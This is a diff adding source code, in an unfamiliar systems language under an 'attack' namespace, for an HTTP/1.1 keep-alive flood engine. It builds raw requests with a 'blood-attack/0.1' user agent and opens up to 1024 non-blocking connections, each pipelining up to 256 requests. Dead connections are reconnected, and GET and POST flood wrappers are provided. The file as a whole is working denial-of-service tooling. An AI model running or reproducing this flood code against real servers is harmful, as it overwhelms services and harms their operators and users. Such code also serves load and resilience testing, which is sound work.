@@ -1,0 +1,607 @@
+namespace attack;
+
+/// HTTP method used by the L7 flood builder.
+@derive(std.Eq, std.Show, Copy)
+pub enum HttpMethod {
+    Get,
+    Post,
+}
+
+pub fn HttpMethod.name(m: HttpMethod) -> str {
+    match m {
+        .Get => "GET",
+        .Post => "POST",
+    }
+}
+
+/// Maximum HTTP request body accepted by [[build_http_request]] (1 MiB).
+pub const HTTP_MAX_BODY: u64 = 1_048_576u64
+/// Maximum raw L7 concurrency accepted by [[http_flood]].
+pub const HTTP_MAX_CONCURRENCY: u64 = 1024u64
+/// Maximum keep-alive pipeline depth (requests in flight per connection).
+pub const HTTP_MAX_PIPELINE: u64 = 256u64
+
+/// Builds one raw HTTP/1.1 keep-alive request. GET has no body; POST uses
+/// `application/x-www-form-urlencoded` and an explicit `Content-Length`. Both include
+/// `Host`, `User-Agent: blood-attack/0.1`, `Accept: */*`, and `Connection: keep-alive`.
+/// `path` must be non-empty and contain no CR/LF/space; `host` must be non-empty and contain
+/// no CR/LF.
+pub fn build_http_request(
+    method: HttpMethod,
+    path: str,
+    host: str,
+    body: str,
+) -> Vec<u8> fails { AttackError } {
+    if path.len() == 0u64 || host.len() == 0u64 || host.len() > 255u64 {
+        fail .BadArgument { arg: ARG_BODY_LEN }
+    }
+    for i in 0..path.len() {
+        let c: u8 = path.byte(i)
+        if c == 13u8 || c == 10u8 || c == 32u8 {
+            fail .BadArgument { arg: ARG_BODY_LEN }
+        }
+    }
+    for i in 0..host.len() {
+        let c: u8 = host.byte(i)
+        if c == 13u8 || c == 10u8 {
+            fail .BadArgument { arg: ARG_BODY_LEN }
+        }
+    }
+    if method is .Post && body.len() > HTTP_MAX_BODY {
+        fail .BadArgument { arg: ARG_BODY_LEN }
+    }
+    let b: std.bytes.Bytes = std.bytes.Bytes.with_capacity(192u64 + path.len() + host.len() + body.len())
+    b.push_str(method.name())
+    b.push_str(" ")
+    b.push_str(path)
+    b.push_str(" HTTP/1.1\r\nHost: ")
+    b.push_str(host)
+    b.push_str("\r\nUser-Agent: blood-attack/0.1\r\nAccept: */*\r\n")
+    if method is .Post {
+        b.push_str("Content-Type: application/x-www-form-urlencoded\r\nContent-Length: ")
+        b.push_u64(body.len())
+        b.push_str("\r\n")
+    }
+    b.push_str("Connection: keep-alive\r\n\r\n")
+    if method is .Post {
+        b.push_str(body)
+    }
+    std.bytes.Bytes.into_vec(move b)
+}
+
+/// Offset of the CRLF CRLF header terminator in a response buffer, or None if incomplete.
+pub fn http_header_end(bs: [u8]) -> Option<u64> {
+    if bs.len() < 4u64 { return .None }
+    for i in 0..(bs.len() - 3u64) {
+        if bs[i] == 13u8 && bs[i + 1u64] == 10u8 && bs[i + 2u64] == 13u8 && bs[i + 3u64] == 10u8 {
+            return .Some(i)
+        }
+    }
+    .None
+}
+
+priv fn ascii_lower(c: u8) -> u8 {
+    if c >= 65u8 && c <= 90u8 { c + 32u8 } else { c }
+}
+
+/// Case-insensitive search for `Content-Length:` at the start of a header line, returning its
+/// decimal value. `header_end` is the offset from [[http_header_end]].
+pub fn http_content_length(bs: [u8], header_end: u64) -> Option<u64> {
+    let needle: [u8; 15] = [99u8, 111u8, 110u8, 116u8, 101u8, 110u8, 116u8, 45u8, 108u8, 101u8, 110u8, 103u8, 116u8, 104u8, 58u8]
+    let scan_end: u64 = header_end + 2u64
+    let line_start: u64 = 0u64
+    let i: u64 = 0u64
+    while i + 1u64 < scan_end {
+        if bs[i] == 13u8 && bs[i + 1u64] == 10u8 {
+            let line_end: u64 = i
+            if line_end >= line_start + 16u64 {
+                let match_ok: bool = true
+                for k in 0..15u64 {
+                    if ascii_lower(bs[line_start + k]) != needle[k] {
+                        match_ok = false
+                        break
+                    }
+                }
+                if match_ok {
+                    let p: u64 = line_start + 15u64
+                    while p < line_end && (bs[p] == 32u8 || bs[p] == 9u8) { p += 1u64 }
+                    if p < line_end && bs[p] >= 48u8 && bs[p] <= 57u8 {
+                        let value: u64 = 0u64
+                        let valid: bool = true
+                        while p < line_end {
+                            let c: u8 = bs[p]
+                            if c < 48u8 || c > 57u8 {
+                                valid = false
+                                break
+                            }
+                            // Saturate absurd lengths instead of overflowing.
+                            if value > 1844674407370955161u64 {
+                                value = 18446744073709551615u64
+                            } else {
+                                value = value * 10u64 + (c - 48u8).to_u64()
+                            }
+                            p += 1u64
+                        }
+                        if valid { return .Some(value) }
+                    }
+                    return .None
+                }
+            }
+            line_start = i + 2u64
+            i += 2u64
+        } else {
+            i += 1u64
+        }
+    }
+    .None
+}
+
+/// Returns the full wire length (headers + CRLFCRLF + body) of one complete response at the
+/// front of `bs`, or None when the header terminator, `Content-Length`, or body is incomplete.
+/// Only Content-Length framed responses are recognized.
+pub fn http_response_len(bs: [u8]) -> Option<u64> {
+    let he: u64 = http_header_end(bs)?
+    let cl: u64 = http_content_length(bs, he)?
+    let total: u64 = he + 4u64 + cl
+    if total <= bs.len() { .Some(total) } else { .None }
+}
+
+@derive(Copy)
+struct HttpSlot {
+    in_use: bool,
+    raw: i32,
+    gen: u64,
+    connecting: bool,
+    want_write: bool,
+    watching_write: bool,
+    send_off: u64,
+    in_flight: u64,
+}
+
+struct HttpEngine {
+    addr: std.sys.SocketAddr,
+    poller: std.sys.Poller,
+    slots: Vec<HttpSlot>,
+    rx: Vec<std.bytes.Bytes>,
+    free: Vec<u64>,
+    tx: std.bytes.Bytes,
+    tx_len: u64,
+    concurrency: u64,
+    pipeline: u64,
+    timer: std.time.Timer,
+    deadline_ns: u64,
+    hard_deadline_ns: u64,
+    stats: Stats,
+    live: u64,
+}
+
+priv fn http_tok(idx: u64, gen: u64) -> std.sys.Token {
+    std.sys.Token { raw: (gen << 32u64) | idx }
+}
+
+/// Closes one live slot, de-registers its descriptor, and accounts for failed requests.
+priv fn http_kill_slot(mut e: HttpEngine, idx: u64, lost: u64, conn_err: bool, abandoned: bool) needs { std.sys.Net, std.sys.Poll } {
+    if !e.slots[idx].in_use { return () }
+    let raw: i32 = e.slots[idx].raw
+    let _ = try std.sys.Poll.deregister(mut e.poller, raw)
+    let fd: std.os.Fd = std.os.from_raw(raw)
+    std.sys.Net.close_quiet(move fd)
+    e.slots[idx].in_use = false
+    e.slots[idx].raw = -1i32
+    e.slots[idx].connecting = false
+    e.slots[idx].want_write = false
+    e.slots[idx].watching_write = false
+    e.slots[idx].send_off = 0u64
+    e.slots[idx].in_flight = 0u64
+    e.rx[idx].clear()
+    if lost > 0u64 {
+        e.stats.failures += lost
+        if abandoned { e.stats.abandoned += lost }
+    }
+    if conn_err {
+        e.stats.failures += 1u64
+    }
+    e.free.push(idx)
+    e.live -= 1u64
+}
+
+/// Recomputes and applies a slot's poll interest. Connecting slots watch Writable only;
+/// connected slots always watch Readable and additionally Writable while a send is pending.
+/// `force` is used right after `connect_finish` when Readable must be added to a registration
+/// that previously watched Writable only.
+priv fn http_update_interest(mut e: HttpEngine, idx: u64, force: bool) -> bool needs { std.sys.Net, std.sys.Poll } {
+    if !e.slots[idx].in_use { return false }
+    let want_w: bool = if e.slots[idx].connecting { true } else { e.slots[idx].want_write }
+    let want_r: bool = !e.slots[idx].connecting
+    if !force && e.slots[idx].watching_write == want_w { return true }
+    let raw: i32 = e.slots[idx].raw
+    let gen: u64 = e.slots[idx].gen
+    let interest: std.sys.Interest = if want_r { std.sys.Interest.of(.Readable) } else { std.sys.Interest.of(.Writable) }
+    if want_w {
+        if want_r {
+            interest = interest.with(.Writable)
+        }
+    }
+    let res: Result<(), std.sys.IoError> = try {
+        std.sys.Poll.modify(mut e.poller, raw, http_tok(idx, gen), interest)?
+        .Ok(())
+    } catch {
+        err => .Err(err)
+    }
+    match res {
+        .Ok(()) => {
+            e.slots[idx].watching_write = want_w
+            true
+        }
+        .Err(_) => {
+            let lost: u64 = e.slots[idx].in_flight
+            http_kill_slot(mut e, idx, lost, true, false)
+            false
+        }
+    }
+}
+
+/// Sends as many complete requests as the pipeline window allows, stopping at WouldBlock or
+/// when the deadline blocks new requests. Partial writes resume from `send_off`.
+priv fn http_drive(mut e: HttpEngine, idx: u64) -> bool needs { std.sys.Net, std.sys.Poll, std.sys.Clock } {
+    if !e.slots[idx].in_use || e.slots[idx].connecting { return false }
+    let raw: i32 = e.slots[idx].raw
+    e.slots[idx].want_write = false
+    let sending: bool = true
+    while sending {
+        let can_new: bool = e.timer.elapsed_ns() < e.deadline_ns
+        if e.slots[idx].send_off == 0u64 && (e.slots[idx].in_flight >= e.pipeline || !can_new) {
+            break
+        }
+        let off: u64 = e.slots[idx].send_off
+        let fd: std.os.Fd = std.os.from_raw(raw)
+        let res: Result<u64, std.sys.IoError> = try {
+            .Ok(std.sys.Net.send_from(fd, e.tx, off)?)
+        } catch {
+            err => .Err(err)
+        }
+        let _ = std.os.into_raw(move fd)
+        match res {
+            .Ok(n) => {
+                if n == 0u64 {
+                    e.slots[idx].want_write = true
+                    break
+                }
+                e.stats.bytes_sent += n
+                e.slots[idx].send_off += n
+                if e.slots[idx].send_off >= e.tx_len {
+                    e.slots[idx].send_off = 0u64
+                    e.slots[idx].in_flight += 1u64
+                    e.stats.attempts += 1u64
+                }
+            }
+            .Err(err) => {
+                if err.kind is std.sys.IoKind.WouldBlock {
+                    e.slots[idx].want_write = true
+                    break
+                }
+                let lost: u64 = e.slots[idx].in_flight
+                http_kill_slot(mut e, idx, lost, true, false)
+                return false
+            }
+        }
+    }
+    e.slots[idx].in_use
+}
+
+/// Drains readable data from a connected slot, parses every complete Content-Length framed
+/// response, and closes the slot on EOF or a non-WouldBlock error. Returns true while alive.
+priv fn http_recv_drain(mut e: HttpEngine, idx: u64) -> bool needs { std.sys.Net, std.sys.Poll } {
+    let raw: i32 = e.slots[idx].raw
+    let draining: bool = true
+    while draining && e.slots[idx].in_use {
+        let fd: std.os.Fd = std.os.from_raw(raw)
+        let res: Result<u64, std.sys.IoError> = try {
+            .Ok(std.sys.Net.recv_upto(fd, mut e.rx[idx], 65536u64)?)
+        } catch {
+            err => .Err(err)
+        }
+        let _ = std.os.into_raw(move fd)
+        match res {
+            .Ok(0u64) => {
+                // Peer closed. Idle keep-alive close is clean; close with requests pending is an error.
+                let lost: u64 = e.slots[idx].in_flight
+                http_kill_slot(mut e, idx, lost, lost > 0u64, false)
+                return false
+            }
+            .Ok(got) => {
+                e.stats.bytes_received += got
+                let parsing: bool = true
+                while parsing {
+                    match http_response_len(e.rx[idx].view_of()) {
+                        .Some(total) => {
+                            e.rx[idx].consume(total)
+                            if e.slots[idx].in_flight > 0u64 {
+                                e.slots[idx].in_flight -= 1u64
+                            }
+                            e.stats.successes += 1u64
+                        }
+                        .None => {
+                            parsing = false
+                        }
+                    }
+                }
+            }
+            .Err(err) => {
+                if err.kind is std.sys.IoKind.WouldBlock {
+                    draining = false
+                } else {
+                    let lost: u64 = e.slots[idx].in_flight
+                    http_kill_slot(mut e, idx, lost, true, false)
+                    return false
+                }
+            }
+        }
+    }
+    e.slots[idx].in_use
+}
+
+/// Opens fresh connections for free slots, at most one attempt per free slot per call so an
+/// unreachable target cannot spin the loop. Immediate connects enter the send path at once;
+/// `InProgress` sockets wait for their first Writable event and `connect_finish`.
+priv fn http_refill(mut e: HttpEngine) needs { std.sys.Net, std.sys.Poll, std.sys.Clock } {
+    let attempts: u64 = e.free.len()
+    let tried: u64 = 0u64
+    while tried < attempts && e.live < e.concurrency {
+        if e.timer.elapsed_ns() >= e.deadline_ns { break }
+        if e.free.len() == 0u64 { break }
+        let popped: Option<u64> = try { .Some(e.free.pop()?) } catch { std.NotFound { .. } => .None }
+        let idx: u64 = match popped {
+            .Some(v) => v,
+            .None => break,
+        }
+        tried += 1u64
+        let started: Option<std.os.TcpConnectStart> = try {
+            .Some(std.sys.Net.connect_start(e.addr)?)
+        } catch {
+            std.sys.IoError { .. } => {
+                e.stats.failures += 1u64
+                e.free.push(idx)
+                .None
+            }
+        }
+        let outcome: Option<(std.os.Fd, bool)> = match move started {
+            .None => Option.None,
+            .Some(.Connected { fd }) => Option.Some((move fd, false)),
+            .Some(.InProgress { fd }) => Option.Some((move fd, true)),
+        }
+        match move outcome {
+            .None => {}
+            .Some((fd, in_progress)) => {
+                let raw: i32 = fd.borrow().raw_fd()
+                let g: u64 = e.slots[idx].gen + 1u64
+                e.slots[idx].gen = g
+                let res: Result<(), std.sys.IoError> = try {
+                    std.sys.Poll.register(mut e.poller, raw, http_tok(idx, g), std.sys.Interest.of(.Writable))?
+                    .Ok(())
+                } catch {
+                    err => .Err(err)
+                }
+                match res {
+                    .Ok(()) => {
+                        e.slots[idx].in_use = true
+                        e.slots[idx].raw = std.os.into_raw(move fd)
+                        e.slots[idx].connecting = in_progress
+                        e.slots[idx].want_write = true
+                        e.slots[idx].watching_write = true
+                        e.slots[idx].send_off = 0u64
+                        e.slots[idx].in_flight = 0u64
+                        e.rx[idx].clear()
+                        e.live += 1u64
+                        if e.live > e.stats.max_inflight { e.stats.max_inflight = e.live }
+                        if !in_progress {
+                            let alive: bool = http_drive(mut e, idx)
+                            if alive {
+                                let _ = http_update_interest(mut e, idx, true)
+                            }
+                        }
+                    }
+                    .Err(_) => {
+                        e.stats.failures += 1u64
+                        std.sys.Net.close_quiet(move fd)
+                        e.free.push(idx)
+                    }
+                }
+            }
+        }
+    }
+}
+
+/// HTTP/1.1 keep-alive L7 flood. Opens up to `concurrency` raw TCP connections with
+/// non-blocking `connect_start` + `Poll` + `connect_finish`, then writes one prebuilt request
+/// repeatedly on each connection with `std.sys.Net.send_from`, keeping up to `pipeline`
+/// requests outstanding per connection. Complete responses are parsed from the per-connection
+/// receive buffer using `Content-Length` and removed as they complete. When a connection dies
+/// or the peer closes it, the slot is cleaned up and reconnected while the window is open.
+///
+/// `attempts` = complete request bytes written, `successes` = complete HTTP responses parsed,
+/// `failures` = connection/read/write errors + in-flight requests lost when a connection died
+/// (plus requests abandoned at the drain cutoff), `bytes_sent`/`bytes_received` count HTTP
+/// wire bytes (headers + body). After `duration_ms`, no new requests are started; in-flight
+/// responses are drained for up to 1000 ms.
+pub fn http_flood(
+    addr: std.sys.SocketAddr,
+    method: HttpMethod,
+    path: str,
+    host: str,
+    body: str,
+    duration_ms: u64,
+    concurrency: u64,
+    pipeline: u64,
+) -> Stats needs { std.sys.Net, std.sys.Poll, std.sys.Clock } fails { std.sys.IoError, AttackError } {
+    if duration_ms == 0u64 { fail .BadArgument { arg: ARG_DURATION_MS } }
+    if concurrency == 0u64 || concurrency > HTTP_MAX_CONCURRENCY { fail .BadArgument { arg: ARG_CONCURRENCY } }
+    if pipeline == 0u64 || pipeline > HTTP_MAX_PIPELINE { fail .BadArgument { arg: ARG_PIPELINE } }
+    let host_hdr: str = if host.len() > 0u64 { host.clone() } else { std.sys.SocketAddr.text(addr) }
+    let req_vec: Vec<u8> = build_http_request(method, path, host_hdr, body)?
+    let tx: std.bytes.Bytes = std.bytes.Bytes.from_vec(move req_vec)
+    let tx_len: u64 = tx.len()
+    let poller_res: Result<std.sys.Poller, std.sys.IoError> = try { .Ok(std.sys.Poll.open()?) } catch { err => .Err(err) }
+    let poller: std.sys.Poller = match poller_res {
+        .Ok(p) => p,
+        .Err(err) => fail err,
+    }
+    let slots: Vec<HttpSlot> = Vec.with_capacity<HttpSlot>(concurrency)
+    let rx: Vec<std.bytes.Bytes> = Vec.with_capacity<std.bytes.Bytes>(concurrency)
+    let free: Vec<u64> = Vec.with_capacity<u64>(concurrency)
+    for i in 0..concurrency {
+        slots.push(HttpSlot {
+            in_use: false,
+            raw: -1i32,
+            gen: 0u64,
+            connecting: false,
+            want_write: false,
+            watching_write: false,
+            send_off: 0u64,
+            in_flight: 0u64,
+        })
+        rx.push(std.bytes.Bytes.new())
+        free.push(i)
+    }
+    let timer: std.time.Timer = std.time.Timer.start()
+    let deadline_ns: u64 = duration_ms * 1_000_000u64
+    let engine: HttpEngine = HttpEngine {
+        addr,
+        poller,
+        slots,
+        rx,
+        free,
+        tx,
+        tx_len,
+        concurrency,
+        pipeline,
+        timer,
+        deadline_ns,
+        hard_deadline_ns: deadline_ns + 1_000_000_000u64,
+        stats: Stats {
+            attempts: 0u64,
+            successes: 0u64,
+            failures: 0u64,
+            abandoned: 0u64,
+            bytes_sent: 0u64,
+            bytes_received: 0u64,
+            elapsed_ns: 0u64,
+            max_inflight: 0u64,
+        },
+        live: 0u64,
+    }
+    let events: Vec<std.sys.PollEvent> = Vec.with_capacity<std.sys.PollEvent>(256u64)
+    let running: bool = true
+    while running {
+        let now_ns: u64 = engine.timer.elapsed_ns()
+        if now_ns < engine.deadline_ns {
+            http_refill(mut engine)
+        }
+        // Count work that still needs draining; connecting/idle slots are closed at exit.
+        let in_flight_total: u64 = 0u64
+        let partial_total: u64 = 0u64
+        for i in 0..concurrency {
+            if engine.slots[i].in_use {
+                in_flight_total += engine.slots[i].in_flight
+                if engine.slots[i].send_off > 0u64 { partial_total += 1u64 }
+            }
+        }
+        let after_window: bool = engine.timer.elapsed_ns() >= engine.deadline_ns
+        if after_window && in_flight_total == 0u64 && partial_total == 0u64 {
+            break
+        }
+        if engine.timer.elapsed_ns() >= engine.hard_deadline_ns {
+            break
+        }
+        let ready: u64 = try {
+            std.sys.Poll.wait(mut engine.poller, mut events, .Some(2_000_000u64))?
+        } catch {
+            std.sys.IoError { .. } => 0u64
+        }
+        if ready > 0u64 {
+            for ev in events {
+                let tok: u64 = ev.token.raw
+                let idx: u64 = tok & 0xffff_ffffu64
+                let g: u64 = tok >> 32u64
+                if idx >= concurrency { continue }
+                if !engine.slots[idx].in_use || engine.slots[idx].gen != g { continue }
+                if engine.slots[idx].connecting {
+                    if ev.writable || ev.error || ev.hangup {
+                        let raw: i32 = engine.slots[idx].raw
+                        let fd: std.os.Fd = std.os.from_raw(raw)
+                        let fin: bool = try {
+                            std.sys.Net.connect_finish(fd)?
+                            true
+                        } catch {
+                            std.sys.IoError { .. } => false
+                        }
+                        let _ = std.os.into_raw(move fd)
+                        if fin {
+                            engine.slots[idx].connecting = false
+                            engine.slots[idx].want_write = true
+                            let alive: bool = http_drive(mut engine, idx)
+                            if alive {
+                                let _ = http_update_interest(mut engine, idx, true)
+                            }
+                        } else {
+                            http_kill_slot(mut engine, idx, 0u64, true, false)
+                        }
+                    }
+                    continue
+                }
+                let alive: bool = true
+                if ev.readable || ev.hangup || ev.error {
+                    alive = http_recv_drain(mut engine, idx)
+                }
+                if alive && (ev.writable || ev.readable) {
+                    alive = http_drive(mut engine, idx)
+                }
+                if alive {
+                    let _ = http_update_interest(mut engine, idx, false)
+                }
+            }
+        }
+    }
+    // Close every remaining slot. Anything still awaiting a response at the hard cutoff is
+    // accounted as abandoned + failed; an empty drain closes cleanly with no extra failure.
+    let elapsed_before_cleanup: u64 = engine.timer.elapsed_ns()
+    let cutoff: bool = elapsed_before_cleanup >= engine.hard_deadline_ns
+    for i in 0..concurrency {
+        if engine.slots[i].in_use {
+            let lost: u64 = engine.slots[i].in_flight
+            if lost > 0u64 {
+                http_kill_slot(mut engine, i, lost, cutoff, cutoff)
+            } else {
+                http_kill_slot(mut engine, i, 0u64, false, false)
+            }
+        }
+    }
+    engine.stats.elapsed_ns = engine.timer.elapsed_ns()
+    std.sys.Poll.close(mut engine.poller) ?? ()
+    engine.stats
+}
+
+/// Convenience wrapper for a keep-alive GET flood.
+pub fn http_get_flood(
+    addr: std.sys.SocketAddr,
+    path: str,
+    host: str,
+    duration_ms: u64,
+    concurrency: u64,
+    pipeline: u64,
+) -> Stats needs { std.sys.Net, std.sys.Poll, std.sys.Clock } fails { std.sys.IoError, AttackError } {
+    http_flood(addr, .Get, path, host, "", duration_ms, concurrency, pipeline)?
+}
+
+/// Convenience wrapper for a keep-alive POST flood with an urlencoded body.
+pub fn http_post_flood(
+    addr: std.sys.SocketAddr,
+    path: str,
+    host: str,
+    body: str,
+    duration_ms: u64,
+    concurrency: u64,
+    pipeline: u64,
+) -> Stats needs { std.sys.Net, std.sys.Poll, std.sys.Clock } fails { std.sys.IoError, AttackError } {
+    http_flood(addr, .Post, path, host, body, duration_ms, concurrency, pipeline)?
+}
